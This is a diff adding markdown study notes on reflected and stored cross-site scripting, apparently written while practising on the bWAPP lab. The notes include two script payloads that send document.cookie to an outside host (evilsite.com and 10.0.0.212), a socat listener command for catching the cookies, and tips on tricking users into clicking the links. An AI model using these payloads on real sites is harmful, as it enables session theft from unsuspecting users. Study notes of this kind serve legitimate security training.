@@ -1,0 +1,16 @@
+-   Cross-site scripting (XSS)
+    -   Reflected
+        -   XSS exploits data that is reflected back to the user
+        -   Test bWAPP for XSS with Javascript ALERT*
+        -   Exploits
+            -   <u>Browser Redirection & Cookie Stealing</u>
+                -   Use Javascript to steal session cookies
+                    1.  Craft URL with reflected XSS
+-   `<script>location.href'http://www.evilsite.com/bogus.php?cookie='+document.cookie;</script>` 3. Use Social Engineering to trick user into clicking link 4. Check listener for connection 5. Use SOCAT 6. `socat TCP-LISTEN:80,reuseaddr,fork -`
+    -   Stored/persistent
+        -   Script gets stored on the DB or Web Server
+            -   Anywhere user input would persist as apart of the page
+                -   Comments are a great for this
+                    -   Use SE to get user to browse site
+                        -   Steal them cookies
+    -   `<script>new Image().src="http://10.0.0.212/bogus.php?output="+document.cookie;</script>`
